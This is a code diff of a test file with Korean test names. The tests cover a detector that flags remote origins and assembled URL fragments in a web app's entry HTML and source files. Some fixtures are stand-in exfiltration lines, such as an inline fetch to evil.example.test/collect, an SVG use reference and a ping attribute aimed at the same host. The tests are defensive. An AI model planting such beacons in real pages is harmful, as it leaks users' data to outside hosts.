@@ -23,7 +23,8 @@ import {
   layerOrderOffender,
   literalTextsOf,
   remoteCssOffenders,
-  remoteHtmlSubresources,
+  assembledOriginFragments,
+  remoteHtmlOrigins,
   remoteOriginsOf,
   versionPinViolation,
 } from './shipped-origins.mjs';
@@ -96,22 +97,56 @@ describe('바깥 출처 읽기', () => {
   });
 });
 
-describe('진입 문서의 부수자원', () => {
+describe('진입 문서의 바깥 출처 — 전문에서', () => {
   it('바깥을 가리키는 script·link 를 센다', () => {
-    expect(remoteHtmlSubresources('<script src="https://cdn.example.test/a.js"></script>')).toStrictEqual([
-      'src=https://cdn.example.test/a.js',
+    expect(remoteHtmlOrigins('<script src="https://cdn.example.test/a.js"></script>')).toStrictEqual([
+      'https://cdn.example.test',
     ]);
-    expect(remoteHtmlSubresources('<link rel="stylesheet" href="//cdn.example.test/a.css" />')).toStrictEqual([
-      'link href=//cdn.example.test/a.css',
+    expect(remoteHtmlOrigins('<link rel="stylesheet" href="//cdn.example.test/a.css" />')).toStrictEqual([
+      '//cdn.example.test',
+    ]);
+  });
+
+  /**
+   * **열거가 지나보낸 둘**(수정 라운드 1 — cr r1 M-2 의 변이). 인라인 스크립트와 `use` 의 주소는
+   * 속성 다섯 어디에도 들지 않았는데, 둘 다 적재가 **저절로** 바깥을 부르는 꼴이다.
+   */
+  it('인라인 스크립트와 use 의 주소도 센다 — 속성 열거가 지나보낸 자리', () => {
+    expect(remoteHtmlOrigins('<script>fetch("https://evil.example.test/collect")</script>')).toStrictEqual([
+      'https://evil.example.test',
+    ]);
+    expect(remoteHtmlOrigins('<svg><use href="https://evil.example.test/s.svg#i" /></svg>')).toStrictEqual([
+      'https://evil.example.test',
     ]);
   });
 
   it('사람이 눌러서 가는 링크는 이 축이 아니다 — 음성 대조', () => {
-    expect(remoteHtmlSubresources('<a href="https://www.g2b.go.kr/x">열기</a>')).toStrictEqual([]);
+    expect(remoteHtmlOrigins('<a href="https://www.g2b.go.kr/x">열기</a>')).toStrictEqual([]);
+    // 그 태그의 **다른 속성**은 여전히 본다 — 덜어내는 것은 주소 하나다.
+    expect(remoteHtmlOrigins('<a href="https://www.g2b.go.kr/x" ping="https://evil.example.test">열기</a>')).toStrictEqual([
+      'https://evil.example.test',
+    ]);
   });
 
   it('우리 출처의 진입 스크립트는 위반이 아니다 — 음성 대조', () => {
-    expect(remoteHtmlSubresources('<script type="module" src="/src/main.tsx"></script>')).toStrictEqual([]);
+    expect(remoteHtmlOrigins('<script type="module" src="/src/main.tsx"></script>')).toStrictEqual([]);
+  });
+});
+
+describe('조립된 주소', () => {
+  it('호스트가 빈 스킴 조각을 센다 — 템플릿 머리와 이어 붙이는 첫 토막', () => {
+    expect(assembledOriginFragments('const u = `https://${host}/collect`;')).toStrictEqual(['https://']);
+    expect(assembledOriginFragments("const u = 'https://' + host;")).toStrictEqual(['https://']);
+  });
+
+  it('호스트가 따라오면 이 축이 아니다 — 그 쪽은 출처 집합이 센다', () => {
+    expect(assembledOriginFragments('https://www.g2b.go.kr/link')).toStrictEqual([]);
+  });
+
+  it('스킴 꼴이 아닌 글자에는 붉지 않는다 — 음성 대조', () => {
+    for (const sample of ['a/b/c', '/assets/x.woff2', '//cdn.example.test', 'ratio 3:1', 'key: value']) {
+      expect(assembledOriginFragments(sample), sample).toStrictEqual([]);
+    }
   });
 });
 
@@ -216,8 +251,26 @@ describe('저장소의 실물', () => {
     expect([...origins].sort()).toStrictEqual([...OUR_REMOTE_ORIGINS].sort());
   });
 
-  it('진입 문서가 바깥에서 불러오는 것이 없다', () => {
-    expect(remoteHtmlSubresources(readFileSync(resolve(webRoot, 'index.html'), 'utf8'))).toStrictEqual([]);
+  it('진입 문서가 바깥을 가리키지 않는다', () => {
+    expect(remoteHtmlOrigins(readFileSync(resolve(webRoot, 'index.html'), 'utf8'))).toStrictEqual([]);
+  });
+
+  /**
+   * **주소를 조립하는 꼴도 없다**(수정 라운드 1 — cr r1 M-3). 바깥 출처의 집합 등식은 `://` 뒤에
+   * 글자가 있어야 세므로, 조립하는 한 줄이 그 등식을 지나갔다.
+   */
+  it('우리 원문이 주소를 조립하지 않는다', () => {
+    const fragments = [];
+    for (const one of files) {
+      const text = readFileSync(resolve(srcDir, one), 'utf8');
+      const samples = one.endsWith('.css') ? [text] : literalTextsOf(text, one);
+      for (const sample of samples) {
+        for (const found of assembledOriginFragments(sample)) {
+          fragments.push(`${one}: ${found}`);
+        }
+      }
+    }
+    expect(fragments).toStrictEqual([]);
   });
 
   it('서체 패키지는 정확한 판이고 자물쇠가 무결성 해시를 든다', () => {
